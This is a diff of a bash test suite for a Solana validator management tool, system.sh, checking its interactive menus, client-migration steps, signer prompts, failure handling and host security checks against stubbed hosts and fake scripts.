+  # At a terminal (HEXIS_ASSUME_TTY stands in for one) the report ends in a question
+  ask_sys() { HEXIS_ASSUME_TTY=1 STUB_RESPONSES="$1" system --host 1.2.3.4 --ssh-key "$WORK/key" "${@:2}"; }
+  out_q="$(ask_sys "$WORK/st-hexis.responses" <<<"q")"
+  it "at a terminal the moves are offered as numbered choices"
+  assert_contains "$out_q" "1) upgrade     Upgrade the Hexis Agave client"
+  it "choosing nothing changes nothing"
+  assert_contains "$out_q" "Nothing was changed."
+  it "and runs no script"
+  assert_not_contains "$out_q" "Running:"
+  it "just pressing Enter is choosing nothing"
+  assert_contains "$(ask_sys "$WORK/st-hexis.responses" <<<"")" "Nothing was changed."
+  it "an answer that is not one of the choices changes nothing"
+  assert_contains "$(ask_sys "$WORK/st-hexis.responses" <<<"9")" "Nothing was changed."
+  out_1="$(ask_sys "$WORK/st-hexis.responses" -- --dry-run <<<"1")"
+  it "a number runs that move through the script that owns it"
+  assert_contains "$out_1" "Running: ./ascend.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag 'v5.0.0+concorde.1' --restart --dry-run"
+  it "the goal's name is taken as well as its number"
+  assert_contains "$(ask_sys "$WORK/st-hexis.responses" -- --dry-run <<<"firedancer")" "Running: ./reawaken.sh stage"
+  it "--print never asks"
+  assert_not_contains "$(ask_sys "$WORK/st-hexis.responses" --print <<<"1")" "What do you want to do?"
+  it "a goal that does not apply is not offered"
+  assert_not_contains "$out" "./system.sh agave"
+  it "a unit name that is not the default is carried in the offered command"
+  assert_contains "$(STUB_RESPONSES=$WORK/st-hexis.responses system "${st[@]}" --agave-service validator)" \
+    "./system.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --agave-service validator"
+
+  # What system.sh does after the script it handed over to returns. The scripts
+  # behind the goals are stood in for by ones that say what they were given and
+  # end with the status asked of them, in a copy of the checkout.
+  fk="$WORK/fake-checkout"; mkdir -p "$fk"
+  cp "$ROOT/system.sh" "$fk/"; cp -R "$ROOT/lib" "$fk/"
+  for s in reawaken.sh ascend.sh; do
+    printf '#!/usr/bin/env bash\necho "FAKE %s $*"\n[[ "$1" == "${FAKE_FAIL_MODE:-}" ]] && exit "${FAKE_RC:-1}"\nexit 0\n' "$s" > "$fk/$s"
+    chmod +x "$fk/$s"
+  done
+  st_host "$WORK/st-jito.responses" 'agave_active=active\nfd_enabled=disabled\nfd_release=\nfd_config=no' "$S_JITO"
+  fsys() { ( cd "$fk" && STUB_RESPONSES="$1" ./system.sh "${@:2}" ) 2>&1; }
+
+  out="$(fsys "$WORK/st-jito.responses" firedancer "${st[@]}")"; rc=$?
+  it "after staging, system.sh says the cutover is the next step"
+  assert_contains "$out" "The next step is the cutover: it stops Jito and starts Firedancer."
+  it "and with nobody to ask, gives the command for it and stops there"
+  assert_contains "$out" "When you are ready:  ./system.sh firedancer --host 1.2.3.4"
+  assert_not_contains "$out" "FAKE reawaken.sh cutover"
+  it "a step that worked ends with status 0"
+  assert_eq "$rc" "0"
+
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" firedancer "${st[@]}" <<<$'\ny')"
+  it "a Jito host has no arb signer, so the firedancer goal asks for one"
+  assert_contains "$out" "The Concorde signs its arb with a keypair"
+  it "and Enter there has one made on the host"
+  assert_contains "$out" "FAKE reawaken.sh stage --host 1.2.3.4 --ssh-key $WORK/key --fd-tag v26.2.0+concorde.1 --generate-signer"
+  it "at a terminal, saying yes carries on into the cutover"
+  assert_order "$out" "FAKE reawaken.sh stage" "FAKE reawaken.sh cutover --host 1.2.3.4 --ssh-key $WORK/key"
+  it "and ends by pointing back at the report"
+  assert_contains "$out" "Done. See how the host is doing:  ./system.sh --host 1.2.3.4"
+
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" firedancer "${st[@]}" <<<"")"
+  it "anything but yes leaves the host staged and does not cut over"
+  assert_not_contains "$out" "FAKE reawaken.sh cutover"
+  assert_contains "$out" "When you are ready:"
+
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" firedancer "${st[@]}" -- --dry-run <<<"y")"
+  it "a dry run of the stage is not followed by an offer to cut over"
+  assert_not_contains "$out" "Cut over now"
+  assert_not_contains "$out" "FAKE reawaken.sh cutover"
+
+  out="$(FAKE_FAIL_MODE=stage FAKE_RC=3 HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" firedancer "${st[@]}" <<<"y")"; rc=$?
+  it "a step that failed is said to have failed, with its status"
+  assert_contains "$out" "'firedancer' did not finish (exit 3). Nothing further was done from here."
+  it "and system.sh ends with that status"
+  assert_eq "$rc" "3"
+  it "and the next step is not offered or run"
+  assert_not_contains "$out" "cutover"
+
+  out="$(FAKE_FAIL_MODE=cutover FAKE_RC=4 HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" firedancer "${st[@]}" <<<$'\ny')"; rc=$?
+  it "a cutover that failed after a good stage is reported with its status"
+  assert_contains "$out" "The cutover did not finish (exit 4)."
+  assert_eq "$rc" "4"
+
+  # The Hexis signer, asked for when the move needs it and it was not given
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" hexis "${st[@]}" <<<"$WORK/nope.json
+$WORK/signer.json")"
+  it "the hexis goal asks for the signer keypair at a terminal"
+  assert_contains "$out" "signing_key.json Hexis gave you"
+  it "a path that is not a file is asked for again"
+  assert_contains "$out" "No such file: $WORK/nope.json"
+  it "and the file given is passed to the script that needs it"
+  assert_contains "$out" "FAKE ascend.sh migrate --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag v5.0.0+concorde.1 --restart --hexis-signer $WORK/signer.json"
+
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" hexis "${st[@]}" <<<"")"
+  it "Enter leaves the signer to be made on the host"
+  assert_not_contains "$(grep FAKE <<<"$out")" "--hexis-signer"
+
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" hexis "${st[@]}" -- --hexis-signer "$WORK/signer.json" </dev/null)"
+  it "a signer given after -- is not asked for again"
+  assert_not_contains "$out" "Path to it on this machine"
+
+  out="$(fsys "$WORK/st-jito.responses" hexis "${st[@]}" </dev/null)"
+  it "with nobody to ask, the signer is not asked for"
+  assert_not_contains "$out" "Path to it on this machine"
+
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-jito.responses" "${st[@]}" <<<"hexis
+$WORK/signer.json")"
+  it "a move chosen from the menu is asked what it needs and then run"
+  assert_contains "$out" "FAKE ascend.sh migrate --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag v5.0.0+concorde.1 --restart --hexis-signer $WORK/signer.json"
+  it "a move that is one step ends by pointing back at the report"
+  assert_contains "$out" "Done. See how the host is doing:"
+
+  out="$(STUB_RESPONSES=$WORK/st-hexis.responses system "${st[@]}" --print)"
   it "offers staging Firedancer with the newest Firedancer release, not the Agave one"
-  assert_contains "$out" "firedancer  ./reawaken.sh stage --host 1.2.3.4 --ssh-key $WORK/key --fd-tag 'v26.2.0+concorde.1'"
+  assert_contains "$out" "runs: ./reawaken.sh stage --host 1.2.3.4 --ssh-key $WORK/key --fd-tag 'v26.2.0+concorde.1'"
 
   it "does not offer going back to Agave on a host that is on Agave"
   assert_not_contains "$out" "rollback"
@@ -2312,20 +2746,23 @@ group "system.sh"
   assert_contains "$(STUB_RESPONSES=$WORK/st-hexis.responses system firedancer "${st[@]}" -- --dry-run --concorde-tables "$T")" "Mode: stage  Host: sol@1.2.3.4"
 
   st_host "$WORK/st-staged.responses" 'agave_active=active\nfd_enabled=disabled\nfd_release=v26.2.0+concorde.1\nfd_config=yes\nagave_release=v5.0.0+concorde.1' "$S_HEXIS"
-  out="$(STUB_RESPONSES=$WORK/st-staged.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/st-staged.responses system "${st[@]}" --print)"
 
   it "once Firedancer is staged, the firedancer goal becomes the cutover"
-  assert_contains "$out" "firedancer  ./reawaken.sh cutover --host 1.2.3.4 --ssh-key $WORK/key"
+  assert_contains "$out" "runs: ./reawaken.sh cutover --host 1.2.3.4 --ssh-key $WORK/key"
 
   st_host "$WORK/st-fd-jag.responses" "agave_active=inactive\nfd_active=active\nfd_enabled=enabled\nfd_release=v26.1.0+concorde.1\nfd_config=yes\njag_snap=up" "$S_JITO$S_HEXIS"
   # --- the four clients a host can be running ---------------------------------
   S_TESTNET="    --expected-genesis-hash 4uhcVJyU9pJkvQyS88uRDiswHXSCkY3zQawwpjk2NsNY ${SL}"
   st_host "$WORK/st-testnet.responses" "agave_active=active\nfd_active=inactive\nfd_enabled=disabled" "$S_TESTNET"
-  kinds_out="$(STUB_RESPONSES=$WORK/st-testnet.responses system "${st[@]}")"
+  kinds_out="$(STUB_RESPONSES=$WORK/st-testnet.responses system "${st[@]}" --print)"
   it "a plain Agave validator on testnet is reported, with no Hexis move offered"
   assert_contains "$kinds_out" "Runs:            plain Agave"
-  assert_contains "$kinds_out" "From here:       nothing — the Hexis builds are mainnet only"
-  assert_not_contains "$kinds_out" "./reawaken.sh"
+  assert_contains "$kinds_out" "hexis, firedancer: not here — the Hexis builds are mainnet only"
+  assert_not_contains "$kinds_out" "--fd-tag"
+  assert_not_contains "$kinds_out" "ascend.sh"
+  it "and is offered vanilla Firedancer, which runs on any cluster"
+  assert_contains "$kinds_out" "runs: ./reawaken.sh stage --host 1.2.3.4 --ssh-key $WORK/key --vanilla --fd-binary <path>"
 
   it "and asking for one there fails with the reason"
   assert_contains "$(STUB_RESPONSES=$WORK/st-testnet.responses system firedancer "${st[@]}" --print || true)" "mainnet only"
@@ -2336,7 +2773,7 @@ group "system.sh"
     printf '%s\n' '*other-firedancer-kind*|jito'
     printf '%s\n' '*other-firedancer*|/etc/firedancer/config.toml'
   } > "$WORK/st-other-fd.responses"
-  kinds_out="$(STUB_RESPONSES=$WORK/st-other-fd.responses system "${st[@]}")"
+  kinds_out="$(STUB_RESPONSES=$WORK/st-other-fd.responses system "${st[@]}" --print)"
   it "a Firedancer taking Jito bundles that these scripts did not install is named as that"
   assert_contains "$kinds_out" "Runs:            Firedancer taking Jito bundles, config /etc/firedancer/config.toml"
 
@@ -2368,13 +2805,13 @@ group "system.sh"
   NO_MONARCH='*monarch@1.2.3.4 true|@fail'
 
   adm_host "$WORK/adm-ok.responses" "" ""
-  out="$(STUB_RESPONSES=$WORK/adm-ok.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/adm-ok.responses system "${st[@]}" --print)"
   it "a host whose default admin user takes the key is left as it is"
   assert_not_contains "$out" "Admin user:"
   assert_not_contains "$out" "--admin-user"
 
   adm_host "$WORK/adm-ubuntu.responses" "" "$NO_MONARCH\n*admin-candidates*|ubuntu\\\\nops\n*ubuntu@1.2.3.4*admin-sudo*|nopass"
-  out="$(STUB_RESPONSES=$WORK/adm-ubuntu.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/adm-ubuntu.responses system "${st[@]}" --print)"
   it "a host without the default admin user gets the one that does hold sudo"
   assert_contains "$out" "Admin user:      ubuntu, with passwordless sudo — there is no 'monarch' login for this key"
 
@@ -2386,12 +2823,12 @@ group "system.sh"
   assert_contains "$(STUB_RESPONSES=$WORK/adm-ubuntu.responses system firedancer "${st[@]}" --print)" "--admin-user ubuntu"
 
   adm_host "$WORK/adm-second.responses" "" "$NO_MONARCH\n*admin-candidates*|deploy\\\\nops\n*deploy@1.2.3.4*admin-sudo*|\n*ops@1.2.3.4*admin-sudo*|pass"
-  out="$(STUB_RESPONSES=$WORK/adm-second.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/adm-second.responses system "${st[@]}" --print)"
   it "a login that holds no sudo is passed over for one that does"
   assert_contains "$out" "Admin user:      ops, with sudo by password"
 
   adm_host "$WORK/adm-none.responses" "" "$NO_MONARCH\n*admin-candidates*|deploy\n*deploy@1.2.3.4*admin-sudo*|"
-  out="$(STUB_RESPONSES=$WORK/adm-none.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/adm-none.responses system "${st[@]}" --print)"
   it "a host with no admin login at all is said to have none"
   assert_contains "$out" "Admin user:      none found"
   assert_contains "$out" "--root-user"
@@ -2404,10 +2841,10 @@ group "system.sh"
 
   adm_host "$WORK/chk-clean.responses" "chk_root_owner=root\nchk_groups=sol users\nchk_sudo=no\nchk_ufw=active\nchk_keys=" ""
   it "a clean host is said to be clean, with what was looked at"
-  assert_contains "$(STUB_RESPONSES=$WORK/chk-clean.responses system "${st[@]}")" "Host checks:     nothing found (owner of /, sol's privileges, firewall, key file modes)"
+  assert_contains "$(STUB_RESPONSES=$WORK/chk-clean.responses system "${st[@]}" --print)" "Host checks:     nothing found (owner of /, sol's privileges, firewall, key file modes)"
 
   adm_host "$WORK/chk-bad.responses" "chk_root_owner=sol\nchk_groups=sol users docker\nchk_sudo=nopass\nchk_ufw=inactive\nchk_keys=/home/sol/staked_identity.json " ""
-  out="$(STUB_RESPONSES=$WORK/chk-bad.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/chk-bad.responses system "${st[@]}" --print)"
   it "a root directory that is not root's is reported with its fix"
   assert_contains "$out" "/ is owned by sol, not root"
   assert_contains "$out" "monarch@1.2.3.4 'sudo chown root:root /'"
@@ -2430,7 +2867,7 @@ group "system.sh"
 
   adm_host "$WORK/chk-unknown.responses" "" ""
   it "a host the checks could not read is not called clean"
-  assert_not_contains "$(STUB_RESPONSES=$WORK/chk-unknown.responses system "${st[@]}")" "Host checks:"
+  assert_not_contains "$(STUB_RESPONSES=$WORK/chk-unknown.responses system "${st[@]}" --print)" "Host checks:"
 
   it "says there is nothing to upgrade on the newest release"
   assert_contains "$out" "upgrade     nothing to do: already on v5.0.0+concorde.1"
@@ -2441,34 +2878,47 @@ group "system.sh"
   assert_contains "$out" "rc=0"
 
   st_host "$WORK/st-fd.responses" 'agave_active=inactive\nfd_active=active\nfd_enabled=enabled\nfd_release=v26.1.0+concorde.1\nfd_config=yes\nagave_release=v5.0.0+concorde.1' "$S_HEXIS"
-  out="$(STUB_RESPONSES=$WORK/st-fd.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/st-fd.responses system "${st[@]}" --print)"
 
   it "reports a host that runs Firedancer, and the Agave client kept behind it"
   assert_contains "$out" "Runs:            Firedancer with the Hexis Concorde"
   assert_contains "$out" "Firedancer:      v26.1.0+concorde.1, firedancer.service active"
 
   it "upgrade on a Firedancer host is the Firedancer upgrade"
-  assert_contains "$out" "upgrade     ./reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --fd-tag 'v26.2.0+concorde.1'"
+  assert_contains "$out" "runs: ./reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --fd-tag 'v26.2.0+concorde.1'"
 
   it "and the way back to Agave is offered"
-  assert_contains "$out" "agave       ./reawaken.sh rollback --host 1.2.3.4 --ssh-key $WORK/key"
+  assert_contains "$out" "runs: ./reawaken.sh rollback --host 1.2.3.4 --ssh-key $WORK/key"
 
   it "never offers the Agave upgrade while Firedancer is the running client"
   assert_not_contains "$out" "ascend.sh"
 
   st_host "$WORK/st-jito.responses" 'agave_active=active\nfd_enabled=disabled\nfd_release=\nfd_config=no\nagave_release=' "$S_JITO"
-  out="$(STUB_RESPONSES=$WORK/st-jito.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/st-jito.responses system "${st[@]}" --print)"
 
   it "a Jito host is offered the move to the Hexis Agave client"
-  assert_contains "$out" "hexis       ./ascend.sh migrate --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag 'v5.0.0+concorde.1' --restart"
+  assert_contains "$out" "runs: ./ascend.sh migrate --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag 'v5.0.0+concorde.1' --restart"
 
-  it "and is told how to switch between Jito and Agave or change version"
-  assert_contains "$out" "./arise.sh --host 1.2.3.4 --ssh-key $WORK/key --identity <staked_identity.json> --vote-account <pubkey> --network <net> --client <jito|agave> --client-version <tag> --restart"
+  it "and the move to vanilla Firedancer, from a binary still to be named"
+  assert_contains "$out" "runs: ./reawaken.sh stage --host 1.2.3.4 --ssh-key $WORK/key --vanilla --fd-binary <path>"
 
-  it "and upgrade there points at arise.sh, which is not run from here"
-  out="$(STUB_RESPONSES=$WORK/st-jito.responses system upgrade "${st[@]}" --print; echo "rc=$?")"
-  assert_contains "$out" "arise.sh upgrades it"
+  it "where arise.sh recorded nothing and validator.sh names no vote account or cluster, plain Agave is a command to complete"
+  assert_contains "$out" "agave       by arise.sh, whose flags for this host could not be worked out. Complete this and run it yourself:"
+  assert_contains "$out" "./arise.sh --host 1.2.3.4 --ssh-key $WORK/key --identity <staked_identity.json> --vote-account <pubkey> --network <net> --client agave --client-version <tag> --restart"
+  it "and so is a newer Jito"
+  assert_contains "$out" "./arise.sh --host 1.2.3.4 --ssh-key $WORK/key --identity <staked_identity.json> --vote-account <pubkey> --network <net> --client jito --client-version <tag> --restart"
+  it "without --print those are one line, not commands"
+  out="$(STUB_RESPONSES=$WORK/st-jito.responses system "${st[@]}")"
+  assert_contains "$out" "upgrade, agave: through arise.sh, whose flags for this host could not be worked out (--print shows the command)"
+  assert_not_contains "$out" "./arise.sh"
+
+  it "and such a goal is not run from here: the command is given, and it fails"
+  out="$(STUB_RESPONSES=$WORK/st-jito.responses system upgrade "${st[@]}"; echo "rc=$?")"
+  assert_contains "$out" "It has recorded no flags on sol@1.2.3.4, and they could not be worked out"
+  assert_contains "$out" "--client jito --client-version <tag> --restart"
   assert_contains "$out" "rc=1"
+  it "--tag fills the version in"
+  assert_contains "$(STUB_RESPONSES=$WORK/st-jito.responses system agave "${st[@]}" --tag v4.4.1 || true)" "--client agave --client-version v4.4.1 --restart"
 
   it "a non-default admin user is passed on to the script that is run"
   assert_contains "$(STUB_RESPONSES=$WORK/st-jito.responses system hexis "${st[@]}" --admin-user ops --print)" \
@@ -2476,7 +2926,7 @@ group "system.sh"
 
   printf '%s\n' '*echo ok*|ok' > "$WORK/st-fresh.responses"
   it "a host with no validator is pointed at arise.sh, which is not run from here"
-  out="$(STUB_RESPONSES=$WORK/st-fresh.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/st-fresh.responses system "${st[@]}" --print)"
   assert_contains "$out" "no validator is set up"
   assert_contains "$out" "./arise.sh --host 1.2.3.4"
 
@@ -2487,24 +2937,236 @@ group "system.sh"
   assert_contains "$out" "rc=1"
 
   st_host "$WORK/st-upfd.responses" 'agave_active=inactive\nfd_active=active\nfd_enabled=enabled\nfd_release=v26.11.0\nfd_config=yes\nfd_arb=no' "$S_JITO"
-  out="$(STUB_RESPONSES=$WORK/st-upfd.responses system "${st[@]}")"
+  out="$(STUB_RESPONSES=$WORK/st-upfd.responses system "${st[@]}" --print)"
 
   it "an vanilla Firedancer these scripts staged is reported as that"
   assert_contains "$out" "Runs:            vanilla Firedancer"
-  assert_not_contains "$out" "Hexis Concorde"
+  assert_not_contains "$(grep 'Runs:' <<<"$out")" "Hexis Concorde"
 
-  it "and is not offered a Hexis release to upgrade to"
-  assert_not_contains "$out" "--fd-tag"
-  assert_contains "$out" "upgrade     vanilla Firedancer has no prebuilt releases: build the new tag for this host, then ./reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --fd-binary <path>"
+  it "its upgrade is from a binary you built, not a Hexis release"
+  assert_contains "$out" "upgrade     Upgrade vanilla Firedancer, v26.11.0 -> a newer build of yours. Restarts it"
+  assert_contains "$out" "runs: ./reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --fd-binary <path>"
 
-  it "the upgrade goal there says how, and runs nothing"
+  it "and it is offered the move to the Hexis Concorde, in one restart"
+  assert_contains "$out" "firedancer  Switch from vanilla Firedancer to the Hexis Concorde, v26.2.0+concorde.1. Restarts Firedancer"
+  assert_contains "$out" "runs: ./reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --fd-tag 'v26.2.0+concorde.1'"
+  it "the vanilla goal has nothing to do there"
+  assert_contains "$(STUB_RESPONSES=$WORK/st-upfd.responses system vanilla "${st[@]}")" "Nothing to do for 'vanilla': sol@1.2.3.4 already runs vanilla Firedancer"
+
+  it "the upgrade goal there needs the binary, and with nobody to ask says how to pass it"
   out="$(STUB_RESPONSES=$WORK/st-upfd.responses system upgrade "${st[@]}"; echo "rc=$?")"
-  assert_contains "$out" "build the new tag for this host"
+  assert_contains "$out" "'upgrade' needs the vanilla Firedancer binary you built: pass it after '--':  -- --fd-binary <path>"
   assert_contains "$out" "rc=1"
   assert_not_contains "$out" "Mode:"
+  it "--tag there is turned down: it names a Hexis release"
+  assert_contains "$(STUB_RESPONSES=$WORK/st-upfd.responses system upgrade "${st[@]}" --tag v26.2.0+concorde.1 || true)" "the goal is 'firedancer'"
 
   it "going back to Agave is still offered there"
-  assert_contains "$(STUB_RESPONSES=$WORK/st-upfd.responses system "${st[@]}")" "agave       ./reawaken.sh rollback --host 1.2.3.4"
+  assert_contains "$(STUB_RESPONSES=$WORK/st-upfd.responses system "${st[@]}" --print)" "runs: ./reawaken.sh rollback --host 1.2.3.4"
+
+  # --- every client to every other ---------------------------------------------
+  # The scripts behind the goals, arise.sh among them, stood in for
+  printf '#!/usr/bin/env bash\necho "FAKE arise.sh $*"\nexit 0\n' > "$fk/arise.sh"; chmod +x "$fk/arise.sh"
+  FD_CC='agave_active=inactive\nfd_active=active\nfd_enabled=enabled\nfd_release=v26.2.0+concorde.1\nfd_config=yes\nfd_arb=yes\nfd_signer=yes'
+  FD_OS='agave_active=inactive\nfd_active=active\nfd_enabled=enabled\nfd_release=v26.11.0\nfd_config=yes\nfd_arb=no'
+  S_MAIN="    --expected-genesis-hash 5eykt4UsFv8P8NJdTREpY1vzqKqZKvdpKuc147dw2N9d ${SL}"
+
+  st_host "$WORK/mv-cc-jito.responses" "$FD_CC" "$S_JITO"
+  out="$(STUB_RESPONSES=$WORK/mv-cc-jito.responses system "${st[@]}" --print)"
+  it "a Concorde host is offered vanilla Firedancer, in one restart"
+  assert_contains "$out" "vanilla     Switch from the Hexis Concorde to vanilla Firedancer, from a build of yours. Restarts Firedancer"
+  assert_contains "$out" "runs: ./reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --vanilla --fd-binary <path>"
+  it "and the way back to the client behind it, under that client's name"
+  assert_contains "$out" "jito        Go back from Firedancer to Jito"
+  assert_not_contains "$out" "agave       Go back"
+  it "the placeholder for the binary never reaches a command that is run"
+  out="$(fsys "$WORK/mv-cc-jito.responses" vanilla "${st[@]}"; echo "rc=$?")"
+  assert_not_contains "$out" "FAKE"
+  assert_contains "$out" "'vanilla' needs the vanilla Firedancer binary you built: pass it after '--':  -- --fd-binary <path>"
+  assert_contains "$out" "rc=1"
+  it "given after '--' it is handed on"
+  assert_contains "$(fsys "$WORK/mv-cc-jito.responses" vanilla "${st[@]}" -- --fd-binary "$WORK/binary")" \
+    "FAKE reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --vanilla --fd-binary $WORK/binary"
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/mv-cc-jito.responses" vanilla "${st[@]}" <<<"$WORK/nope
+$WORK/binary")"
+  it "at a terminal it is asked for, again when the path is not a file"
+  assert_contains "$out" "No such file: $WORK/nope"
+  assert_contains "$out" "FAKE reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --vanilla --fd-binary $WORK/binary"
+  out="$(STUB_RESPONSES=$WORK/mv-cc-jito.responses system "${st[@]}" --print)"
+  it "the hexis goal there is one move: the Hexis Agave client goes in behind Firedancer, which is then left for it"
+  assert_contains "$out" "hexis       Move from Firedancer to the Hexis Agave client v5.0.0+concorde.1: installs it behind Firedancer, then stops Firedancer and starts it"
+  it "installing it restarts nothing, since Firedancer is what runs"
+  assert_contains "$out" "runs: ./ascend.sh migrate --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag 'v5.0.0+concorde.1'"
+  assert_not_contains "$(grep 'ascend.sh migrate' <<<"$out")" "--restart"
+  assert_contains "$out" "then: ./reawaken.sh rollback --host 1.2.3.4 --ssh-key $WORK/key"
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/mv-cc-jito.responses" hexis "${st[@]}" <<<"$WORK/signer.json")"
+  it "run, it asks for the signer and goes from one script to the other"
+  assert_order "$out" "FAKE ascend.sh migrate --host 1.2.3.4 --ssh-key $WORK/key --hexis-tag v5.0.0+concorde.1 --hexis-signer $WORK/signer.json" \
+    "FAKE reawaken.sh rollback --host 1.2.3.4 --ssh-key $WORK/key"
+  out="$(FAKE_FAIL_MODE=migrate FAKE_RC=5 fsys "$WORK/mv-cc-jito.responses" hexis "${st[@]}"; echo "rc=$?")"
+  it "when the install fails, Firedancer is not left"
+  assert_not_contains "$out" "FAKE reawaken.sh rollback"
+  assert_contains "$out" "rc=5"
+  out="$(FAKE_FAIL_MODE=rollback FAKE_RC=6 fsys "$WORK/mv-cc-jito.responses" hexis "${st[@]}"; echo "rc=$?")"
+  it "when the switch fails, the move is said to be half done"
+  assert_contains "$out" "'hexis' is half done (exit 6)"
+  assert_contains "$out" "rc=6"
+  it "a dry run of it is a dry run of both halves"
+  assert_contains "$(fsys "$WORK/mv-cc-jito.responses" hexis "${st[@]}" -- --dry-run)" "FAKE reawaken.sh rollback --host 1.2.3.4 --ssh-key $WORK/key --dry-run"
+
+  st_host "$WORK/mv-cc-hexis.responses" "$FD_CC" "$S_HEXIS"
+  it "with the Hexis Agave client behind Firedancer, the hexis goal goes back to it"
+  assert_contains "$(STUB_RESPONSES=$WORK/mv-cc-hexis.responses system hexis "${st[@]}" --print)" "Would run: ./reawaken.sh rollback --host 1.2.3.4 --ssh-key $WORK/key"
+
+  it "a vanilla host with no arb signer is asked for one on the way to the Concorde"
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/st-upfd.responses" firedancer "${st[@]}" <<<"$WORK/signer.json")"
+  assert_contains "$out" "The Concorde signs its arb with a keypair"
+  assert_contains "$out" "FAKE reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --fd-tag v26.2.0+concorde.1 --hexis-signer $WORK/signer.json"
+  st_host "$WORK/mv-os-signer.responses" "$FD_OS\nfd_signer=yes" "$S_JITO"
+  it "and is not asked when one was left on the host"
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/mv-os-signer.responses" firedancer "${st[@]}" <<<"")"
+  assert_not_contains "$out" "signs its arb"
+  assert_contains "$out" "FAKE reawaken.sh upgrade --host 1.2.3.4 --ssh-key $WORK/key --fd-tag v26.2.0+concorde.1"
+
+  # Staged, not running: the goal has to match what is staged
+  st_host "$WORK/mv-staged-os.responses" 'agave_active=active\nfd_enabled=disabled\nfd_release=v26.11.0\nfd_config=yes\nfd_arb=no' "$S_JITO"
+  out="$(STUB_RESPONSES=$WORK/mv-staged-os.responses system "${st[@]}" --print)"
+  it "with vanilla Firedancer staged, the vanilla goal is the cutover"
+  assert_contains "$out" "vanilla     Move to vanilla Firedancer, step 2 of 2: stop Jito and start v26.11.0"
+  it "and the firedancer goal stages the Concorde instead of cutting over to the wrong one"
+  assert_contains "$out" "runs: ./reawaken.sh stage --host 1.2.3.4 --ssh-key $WORK/key --fd-tag 'v26.2.0+concorde.1'"
+  it "with the Concorde staged, the vanilla goal stages vanilla Firedancer"
+  assert_contains "$(STUB_RESPONSES=$WORK/st-staged.responses system vanilla "${st[@]}" --print)" \
+    "Would run: ./reawaken.sh stage --host 1.2.3.4 --ssh-key $WORK/key --vanilla --fd-binary <path>"
+
+  # A plain Agave validator.sh names no Block Engine
+  st_host "$WORK/mv-agave.responses" 'agave_active=active\nfd_enabled=disabled\nfd_release=\nfd_config=no' "$S_MAIN"
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/mv-agave.responses" vanilla "${st[@]}" <<<"$WORK/binary
+not a url
+https://ams.mainnet.block-engine.jito.wtf
+lots
+700
+n")"
+  it "from plain Agave, the first Firedancer config is asked which Block Engine to use"
+  assert_contains "$out" "plain Agave takes no Jito bundles, so validator.sh names no Block Engine for Firedancer to use."
+  assert_contains "$out" "Not a URL: not a url"
+  it "and what the Jito tip commission is"
+  assert_contains "$out" "A number, e.g. 500"
+  assert_contains "$out" "FAKE reawaken.sh stage --host 1.2.3.4 --ssh-key $WORK/key --vanilla --fd-binary $WORK/binary --block-engine-url https://ams.mainnet.block-engine.jito.wtf --commission-bps 700"
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/mv-agave.responses" vanilla "${st[@]}" <<<"$WORK/binary
+")"
+  it "Enter there is no bundles"
+  assert_contains "$out" "--fd-binary $WORK/binary --no-block-engine"
+  out="$(HEXIS_ASSUME_TTY=1 fsys "$WORK/mv-agave.responses" vanilla "${st[@]}" <<<"$WORK/binary
+https://ams.mainnet.block-engine.jito.wtf")"
+  it "a commission that is never given ends the move instead of asking for ever"
+  assert_contains "$out" "Nothing was changed."
+  assert_not_contains "$out" "FAKE"
+
+  # Jito and plain Agave are arise.sh's: run from here with the flags it recorded
+  REC='*head -n 100 /home/sol/.arise-flags*|# recorded 2026-11-28 14:03 CST\n--vote-account VoTe111\n--network mainnet\n--client jito\n--client-version v4.4.1-jito\n--client-repo https://github.com/jito-foundation/jito-solana.git\n--commission-bps 500\n--hexis\n--hexis-tag v5.0.0+concorde.1\n--poh-pinned-core 4'
+  mv_rec() { st_host "$1" "$2" "$3"; printf '%s\n' "$REC" '*cp -p /home/sol/validator.sh*|copied' >> "$1"; }
